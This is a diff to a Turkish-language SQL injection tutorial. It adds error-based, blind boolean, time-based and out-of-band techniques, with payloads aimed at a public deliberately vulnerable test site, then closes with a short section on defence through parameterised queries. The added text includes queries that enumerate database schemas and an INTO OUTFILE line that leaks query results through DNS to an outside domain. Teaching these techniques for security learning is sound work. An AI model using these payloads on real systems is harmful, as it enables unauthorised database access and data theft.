@@ -353,7 +353,7 @@ Veritabanına direkt erişimin var gibi ama senden önce yazılanlardan kurtulam
 
 Veritabanında peşpeşe sorgu yazmaya imkan sağlayan bir operand vardır: UNION
 # SQL Injection Tipleri
-## UNION SQL Injection
+## UNION SQL INJECTION
 
 ```sql
 SELECT * FROM haberler WHERE id = 1
@@ -512,7 +512,7 @@ MySQL için information_theme kullanıyoruz fakat diğer farklı veritabanları 
 
 ***
 
-## Error Based SQL Injection
+## ERROR BASED SQL INJECTION
 try-exception olmadığında nasıl olacak?
 
 ```python
@@ -528,6 +528,385 @@ else:
 ```
 
 Syntax hatası olduğunda karşımızda direkt olarak bir hata dönüyorsa buradan veri çekmek için güzel bir yol vardır.
+
+# sqli_11_error_based
+normal sorgu sonuna yalnızca tek tırnak koyduğumuzda dönen hata
+SQL Injection öğreniyorsan her zaman bir yanda da query altında egzersiz yapabileceğin bir veritabanı açık bulunsun. 
+
+ExtractValue() helper fonksiyonu ne işe yarıyor: 
+
+Bu fonksiyon parametre olarak XML alıp bu XML’i parse edip belirttiğin filtreye göre değer dönmesini sağlayabiliyorsun.
+# sqli_12_extract
+
+Biz örneğimize geri dönecek olursak tek tırnak yerine şunu yazacak olursak 
+
+> [http://testphp.vulnweb.com/listproducts.php?cat=1'mehmet'](http://testphp.vulnweb.com/listproducts.php?cat=1%27mehmet%27)
+
+aldığımız hatada da bir farklılık oluyor. Yazdığımız mehmet ifadesi de gözüküyor.
+# sqli_13_mehmet
+Demek ki mehmet ifadesi veritabanına kadar gidiyor ve veritabanındaki hatada da bulunuyor. Biz bu mehmeti dinamik olarak değiştirip aradığım veri ile buluşturtup veri döndürtsem nasıl olur? Bu yüzden de burada extractvalue() fonksiyonunu kullanacağız.
+
+
+# SQLI 14 rand (rand: xml olmayan rastgele bir değer döndürüyor.) ve 15 subquery (ilk sorguda hata almayı başardık. böylelikle yeni bir yöntem ortaya çıkardık o da : subquery. yeni bir select yazarak database adına eriştik)
+
+Yani ilk sitemize uyarlarsak
+
+```sql
+www.x.com/?id=extractvalue(rand(), concat(1,(SELECT database())))
+
+SELECT * FROM haberler WHERE id = extractvalue(rand(), concat(1,(SELECT database())));
+```
+
+Şimdi zafiyetli sitemizde deneyelim.
+
+> http://testphp.vulnweb.com/listproducts.php?cat=extractvalue(rand(), concat(1,(SELECT database())))
+
+
+# sqli_16
+database adını elde ettik.
+
+***
+
+## AND - OR - TIRNAK KULLANIMI
+
+sorgu yapısı şöyle olsaydı:
+
+```python
+query = "SELECT * FROM haberler WHERE id = ' " + id + " ' "
+```
+
+artık 2-1 yazdığımızda referans noktamıza dönemeyeceğiz. sorgu id = ‘2-1’ olacak. 
+
+```sql
+SELECT * FROM haberler WHERE id = '2-1'
+```
+
+### AND
+
+fakat
+
+> [www.x.com/?id=1’](http://www.x.com/?id=1%E2%80%99) and ‘1’=’1
+
+yazarsak
+
+```sql
+SELECT * FROM haberler WHERE id = '1' and '1'='1';
+```
+
+1 = 1 olduğu için direkt olarak id’ye bakar sorgu ve referans noktamıza erişebiliriz. 2. Requestte burayı 2 yaparsak da (2, 1’e eşit olmadığı için) referansı görmeyeceğiz. Böylelikle sql injection olup olmadığını test edebiliriz.
+
+```sql
+SELECT * FROM haberler WHERE id = '1' and '2'='1';
+```
+### OR
+
+or kullanmak tehlikeli olabilir, çünkü SELECT değil de DELETE sorgusu çalışıyor olursa tüm tabloyu silme tehlikesi ile karşı karşıya kalabilirsin. Direkt olarak spesifik authentication bypass’ları denemiyorsan ve ne yaptığından emin değilsen or kullanmak doğru değil.
+
+farklı bir seçenek olarak da 
+
+> [www.x.com/?id=1’](http://www.x.com/?id=1%E2%80%99) and 1=1 #
+> 
+
+```sql
+SELECT * FROM haberler WHERE id = '1' and 1=1 #'
+```
+
+ya da başka bir örnek için id = 3 olan sorguyu referans alıp xor operandı ile 2^1 yazarak yine referansa dönmeyi deneyebiliriz.
+
+### SORGUDA WHERE - IN ifadesi olursa
+
+> [www.x.com/?id=1](http://www.x.com/?id=1)) UNION SELECT #
+> 
+
+```sql
+SELECT * FROM haberler WHERE id IN (1) UNION SELECT #)
+```
+
+## EN AZ TEST İLE SQLi TESPİT ETME YÖNTEMİ
+
+```sql
+SELECT * FROM users WHERE id = '1';
+```
+
+ifadesi bildiğimiz gibi 1 değerini döndürüyordu. Biz sonuna bir tırnak daha koyduğumuzda hata verecektir. Fakat bir tırnak daha koyarsak tırnak tırnağı escape edecek ve birleştirme işlemi yaparak tekrar bize 1 değerini döndürecektir. Böylelikle true - false yaparak sql injection olup olmadığını test edebiliriz.
+
+```sql
+SELECT * FROM users WHERE id = '1''';
+```
+
+
+***
+
+## Boolen-Based SQLi / Blind SQLi 
+
+Backend kodumuz şu şekilde olursa neler değişir?
+
+```python
+id = request.get('id')
+
+query = "SELECT * FROM haberler WHERE id ="+id
+
+result = db.executr(query)
+
+if result.size() > 0:
+	print("HABER VAR") #değişen kısım yalnızca burası
+else:
+	print("HABER YOK")
+```
+
+SELECT sorgusunun sonucunu artık ekrana yazdırmıyor. 
+
+> [www.x.com/?id=1](http://www.x.com/?id=1) and 1=1
+ 
+
+```sql
+SELECT * FROM haberler WHERE id = 1 and 1=1 
+```
+
+sorgusunun sonucunda ne görürüz. `HABER VAR`
+
+peki aşağıdaki 3 kod arasında bir fark var mı?
+
+```sql
+SELECT * FROM haberler WHERE id = 1 and 1=1
+SELECT * FROM haberler WHERE id = 1 and (SELECT 1)=1
+SELECT * FROM haberler WHERE id = 1 
+```
+
+`YOK`.  İkincide sub-select yazarak true - false oynamaya başlıyorsun. (SELECT 1)=2 şeklinde değiştirerek referans noktasının değiştirini görebiliriz. Biz de burada SUBSTRING() kullanırız.
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and SUBSTRING(
+	'MEHMET' //string ifade
+	,1      //hangi karakterden
+	,1      //hangi karaktere kadar seçeceğidir
+	
+)=1
+```
+
+Bu SUBSTRING bize `M `değerini döndürür. Aynı şekilde
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and SUBSTRING(
+	(SELECT 'MEHMET')
+	,1     
+	,1      
+	
+)=1
+```
+
+sorgusu da aynı sonucu verir. MEHMET yerine artık elde etmek istediğimiz şeyi yazabiliriz.
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and SUBSTRING(
+	(SELECT table_name FROM information_schema.tables WHERE
+	table_schema = database())
+	,1     
+	,1      
+	
+)=1
+```
+
+Tablo isimlerini böylelikle almış olduk. Fakat bunlar ******************users,articles…****************** şeklinde array dönecek. Fakat bu ilk parametrenin string dönmesi gerekiyor yoksa nereyi böleceğini bilemez bu yüzden bir LIMIT ekliyoruz.
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and SUBSTRING(
+	(SELECT table_name FROM information_schema.tables WHERE
+		table_schema = database() LIMIT 1,1)
+	,1     
+	,1      
+	
+)=1
+```
+
+Artık burası yalnızca *****u (yukarıdaki örnekte mehmetin ilk harfi olan m dönmüştü, burada da users tablosunun ilk harfi olan u)***** dönecek.  Peki sondaki true - false yaptığımız kısmı değiştirirsek ve a yazarsak sonuç ne olacaktır? 
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and SUBSTRING(
+	(SELECT table_name FROM information_schema.tables WHERE
+		table_schema = database() LIMIT 1,1)
+	,1     
+	,1      
+	
+)='a'
+```
+
+********u eşit mi a’ya.******** Hayır, `HABER YOK `dönecek. 
+
+a yerine sürekli değiştirerek farklı şeyler yazacağız a,b,c,d,e,f…u…
+
+u eşit mi u’ya. Evet bu sefer `HABER VAR `dönecek. Böylelikle öğreneceğiz ki bu veritabanındaki ilk tablo adının ilk harfi ‘u’. Şimdi 2. parametreyi 2 yapıp tekrardan a,b,c,d,e… şeklinde deneyeceğiz ve tablonun ikinci harfini bulmaya çalışacağız.
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and SUBSTRING(
+	(SELECT table_name FROM information_schema.tables WHERE
+		table_schema = database() LIMIT 1,1)
+	,2     
+	,1      
+	
+)='a'
+```
+
+Bunda da diğer harflerde HABER YOK derken *s* harfi geldiğinde `HABER VAR `diyecek. Böylelikle tablo adımızın ikinci harfinin s olduğunu ve şimdiden tablo adımızın “us….” olduğunu biliyoruz. 2. parametreyi değiştire değiştire “users” tablosunun adını elde edebilirsin. 
+
+Şimdi *****users***** tablosunu bulduk diğer tabloların adını bulmak için ne yapacağız? 2 ve 3. parametreyi 1 yapıp yalnızca LIMIT ifadesinin parametrelerini değiştireceğiz ve sonraki adımlar bir önceki ile tamamen aynı. Yani diğer bir tablo adını bulmak için:
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and SUBSTRING(
+	(SELECT table_name FROM information_schema.tables WHERE
+		table_schema = database() LIMIT 2,1)
+	,1     
+	,1      
+	
+)='a'
+```
+
+Bunu tek tek yazarak uğraşmak yerine iç içe for döngüsü ile bu denemeleri yapan bir program yazılabilir. Fakat biz şanssız biri isek tek bir karakteri bulabilmek için ~70 sorgu yapmamız gerekiyor. Bu da çok fazla zaman kaybı demektir. Bizi yavaşlatan şeyden kurtulmamız gerekiyor. Bizi burada yavaşlatan şey de tek tek tüm karakterleri bir başka karakterle karşılaştırmaktır. Bundan kurtulmak için ASCII’yi ve ****************binary search’****************i kullanacağız. 
+
+*Binary search:* Aritmatiksel ortalamanın mantığından doğmuştur. Temelde sayı oyunu ile anlatılabilir. Aklımdan 1 ile 100 arasında bir sayı tuttum. Burada deneme sayısını azaltmak için tam ortadaki sayıyı yani 50’yi söyleriz. Sayıyı tutan kişi bize tuttuğu sayının “50’den büyük” ya da “50’den küçük” olduğunu söyler böylelikle deneme sayısını yarıya indirmiş oluruz. Eğer 50’den büyük derse de bu sefer 50 ile 100 arasındaki sayıların ortasında bulunan 75’i söyleriz. Ve bu böyle böyle gider. Bu yöntem sayesinde zamandan ve enerjiden tasarruf ederiz. Şimdi bunu bu sorgumuzda ASCII’den yardım alarak kullanalım.
+
+*ASCII:* her karakterin bir sayısal karşılığı vardır ve bunun tablosuna ASCII tablosu denir
+
+# sqli_17_ascii
+Bu tabloda bize gerekli olan kısım yalnızca kırmızı çerçeve içerisindeki 32 ve 127 arasındaki kısım. ikisini topladığımızda 159 yapıyor, düz hesap 160 diyelim. Yukarıda anlattığımız sebepten dolayı tam arada olan sayıyı yani 80’i alalım. 
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and ASCII(
+SUBSTRING(
+	(SELECT table_name FROM information_schema.tables WHERE
+		table_schema = database() LIMIT 1,1)
+	,1     
+	,1      
+	
+)) > 80
+```
+
+`HABER VAR `dönerse de yalnızca 80-127 arasındaki sayılara bakmamız gerekir. Sonrasında da bu aralıkta bulunan orta nokta yani 104 yazılarak denenir. Böylelikle zamandan kazanılır. users’ı bulduk sonrasında onun kolonlarına da aynı yöntem, mantık ve ufak bir değişiklikle bakılabilir:
+
+```sql
+SELECT * FROM haberler WHERE 
+id = 1 and ASCII(
+SUBSTRING(
+	(SELECT column_name FROM information_schema.columns WHERE
+		table_name= 'users' LIMIT 1,1)
+	,1     
+	,1      
+	
+)) > 80
+```
+
+
+***
+
+## Time Based SQLi
+
+Kodumuzu biraz daha değiştirelim. 
+
+```python
+id = request.get('id')
+
+query = "SELECT * FROM haberler WHERE id ="+id
+
+result = db.executr(query)
+
+print("MDISEC :)")
+```
+
+Bu sefer veritabanında aradığın değeri bulsan da bulmasan da sana hep `MDISEC :) `diyor. 
+
+```sql
+SELECT * FROM users WHERE id = IF(1=1,1,0);
+```
+
+If (eğer) 1, 1’e eşitse 1 dön değilse 0 dön anlamına gelen yeni bir ifade ekledik. Bunun sonucunda 1 dönecektir. 
+
+```sql
+SELECT * FROM users WHERE id = IF(SUBSTRING(,,))='a',sleep(5),0);
+```
+
+sleep(5) : 5 saniye uyutuyor. 
+
+Bunun anlamı da şudur: 
+
+Bilgisayarın browser’ından HTTP Request çıktı. Evindeki router’dan geçti. Kurumun firewall’undan geçti, load balancer’ından döndü. Aradaki API Gateway’e geldi ……… Sql sorgusu oluştu, veri tabanına verildi ve veritabanı sleep(5) diyene kadar aradaki herkes 5 saniye bekleyecek. Referans noktamızın requestinin ve responsunun arasındaki süre 5 saniyeden fazlaysa sorgun çalıştı demektir. 
+
+Fakat bu 5 saniye tüm server’ı uyutup diğer kullanıcıların kullanımını zorlaştırıp bir DoS etkisi yaratıyor mu? Hayır, veritabanı aynı anda birden fazla sorgu çalıştırabiliyor.
+# sqli_18_sleep
+5 yazdık fakat 20 saniye bekledi. Çünkü her entry için çalışıyor ve arkada 4 adet entry (tablo) var. Bunu yalnızca bir tane için yapmak istersek 
+
+```sql
+SELECT * FROM users WHERE id = 1 and 1 = IF(1=1,sleep(1),0);
+```
+
+***
+
+## OUT of BAND SQL INJECTION
+
+```python
+id = request.get('id')
+
+rabbitmq.pushTask('report_generate',id) 
+
+print("selam")
+```
+
+Web uygulaması *rabbitmq* adındaki servise gitti senden aldığı değeri push etti. Senden id’yi alıypr key value - in memory servisine yazıyor. Kurumun içinde de hiç görmediğin bir uygulama var. Key’e yazılan integerları toplayıp SQL sorgularını da kullanarak bir rapor  üretiyor. Sen artık sleep() yazsan bile veritabanı uyumuyor çünkü sqli senin konuştuğun uygulamada yok. O senden veriyi alıp başka bir sisteme gönderiyor. 
+
+windows özelinde çalışacak bir örnek:
+
+# sqli_19_outfile (INTO OUTFILE diske bir veri yazıyor) ve  sqli_19_hacker
+
+hacker.mdise.com domain’ine samba bağlanır. Samba protokolü ile bu domain’in 445’ine gitmeye çalışır. Fakat bu domain’i çözmesi gerekir. Bu yüzden veritabanı işletim sisteminden bu kaynağı istediğinde windows, üzerindeki DNS sunucusuna gidip hacker.mdise.com ‘u soracak. Bunun subdomain’ine subselect sorgusu yazarsak mdise.com’un dns sunucusunda dns sorgusu görürsün. SQL Injection aracılığı ile DNS üzerinden veri çıkarma.
+
+```sql
+SELECT 'mehmet' INTO OUTFILE '\\\'+(SELECT 'mehmet')+'.mdisec.com/a';
+```
+
+ikinci select sorgusundaki ‘mehmet’ yerine çalıştırmak istediğin sorguyu yaz.
+
+# KURUMSAL AĞLARDA BU MİMARİ NASILDIR?
+Kendi örneğimize göre kurumsal mimariyi çizelim
+# sqli_20_dmz
+
+DNS haricindekilerin internete çıkışı yoktur. Samba protokolü dışarı çıkamaz. Çıkabilen tek kişi DNS server’dır ve dışarı çıkıp DNS talebini sorabilir. Biz gidip işletim sistemine mdisec.com’u getir dediğinde veritabanı işletim sisteminden bu kaynağı ister. Veritabanı kendi üzerinde ayarlanmış olan DNS sunucusuna sorar, o da dışarı çıkar internette dolaşır. Root DNS’leri dolaşır ve Name Server’a gider. Sen de orada çıkartmak istediğin veriyi görürsün. 
+
+# DEFANS KISMI 
+
+bizim kodumuz nasıldı? 
+
+```python
+id = request.get('id')
+
+query = "SELECT * FROM haberler WHERE id="+id
+
+db.execute(query)
+
+print("selam")
+```
+## ORM (Objet Relational Mapping)
+ORM arkada sql sorgusu üretiyor ama bizim yazdığımız gibi değil de placeholder kullanarak yapıyor. Inputları parametrelendirmemiz gerekiyor. 
+
+```python
+class Haberler(Table):
+	id = db.aut() #auto increment, aritmatik artıyor
+
+Haberler.filter(id).get() #SQL sorgusu artık yazmıyoruz, bir programlama dili yazıyoruz.
+
+```
+
+```sql
+SELECT * FROM haberler WHERE id :id 
+```
+
+Senin datalarının data olarak kalması gerekiyor, sorgu olarak iş görmeye başlarsa sqli ortaya çıkıyor. Payload’ların semantic analizi geçemiyor olması gerekiyor.
 
 
 
